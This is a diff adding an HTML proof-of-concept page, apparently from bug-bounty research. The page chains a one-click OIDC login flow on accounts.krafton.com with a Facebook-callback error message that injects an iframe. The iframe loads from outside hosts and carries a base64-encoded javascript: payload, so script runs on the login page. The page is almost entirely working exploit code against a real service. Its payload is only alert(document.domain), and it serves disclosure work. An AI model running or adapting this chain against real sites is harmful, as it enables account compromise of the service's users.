@@ -1,0 +1,27 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>One-click delivery, finding 11929</title>
+<!-- Authorized security research. Harmless alert(document.domain) only. Finding 11929.
+     One click makes a browser do /oidc/auth, /auth/facebook/callback, /oidcViews/en/oidclogin in that order.
+     The popup is opened by a sandboxed frame, so a Cross-Origin-Opener-Policy answer in it is a network error
+     and the login page behind the 302 should never load. -->
+<h3>Authorized security test (alert only)</h3>
+<iframe id=f sandbox="allow-scripts allow-popups" width=420 height=90></iframe>
+<pre id=log></pre>
+<script>
+const q=new URLSearchParams(location.search), D1=+(q.get('d1')||2500), D2=+(q.get('d2')||2500), STAY=q.has('stay');
+const B='https://accounts.krafton.com';
+const AUTH=B+'/oidc/auth?client_id=cee838e9-4987-411c-8274-89ed8bf81b4d&redirect_uri=https%3A%2F%2Fpubg.com%2Fmain&response_type=code&scope=openid&prompt=login&state=zqm1&code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM&code_challenge_method=S256';
+const MARK='<iframe id="sec-cpt-if" data-hostname="/\\httpbun.com/mix/s=428/b64=eyJzZWMtY3AtY2hhbGxlbmdlIjoidHJ1ZSIsInByb3ZpZGVyIjoiY3J5cHRvIiwiY2hsZ19kdXJhdGlvbiI6MSwiYnJhbmRpbmdfdXJsX2NvbnRlbnQiOiJhYm91dDpibGFuayIsImNobGdlX2NvbnRlbnRfdXJsIjoiamF2YXNjcmlwdDphbGVydChkb2N1bWVudC5kb21haW4pLy8ifQ==?x=" src="//tanknight.blog/poc/p/ukhmhnk59q/frame.html"></iframe>';
+const CB=B+'/auth/facebook/callback?error_code=100&error_message='+encodeURIComponent(MARK);
+const L=B+'/oidcViews/en/oidclogin';
+let lines=[]; const add=s=>{lines.push(new Date().toISOString().slice(11,23)+' '+s);log.textContent=lines.join('\n');localStorage.zqlog=log.textContent};
+if(q.has('show')) log.textContent=localStorage.zqlog||'';
+f.srcdoc=`<button id=b style="font-size:20px">Start</button><script>
+const S=s=>parent.postMessage(s,'*'); let w;
+const st=t=>{let r=t+' closed='+w.closed;try{r+=' href='+w.location.href}catch(e){r+=' href='+e.name}S(r)};
+b.onclick=()=>{w=window.open(${JSON.stringify(AUTH)},'zqw');S('open auth '+(w?'handle':'null'));if(!w)return;
+ setTimeout(()=>{st('before cb');try{w.location=${JSON.stringify(CB)};S('cb set')}catch(e){S('cb err '+e)}},${D1});
+ setTimeout(()=>{st('before go');try{w.close()}catch(e){}st('after close');S('GO')},${D1+D2});
+};<\/script>`;
+onmessage=e=>{ if(e.source!==f.contentWindow) return; add(e.data); if(e.data==='GO'&&!STAY) location.href=L; };
+</script>
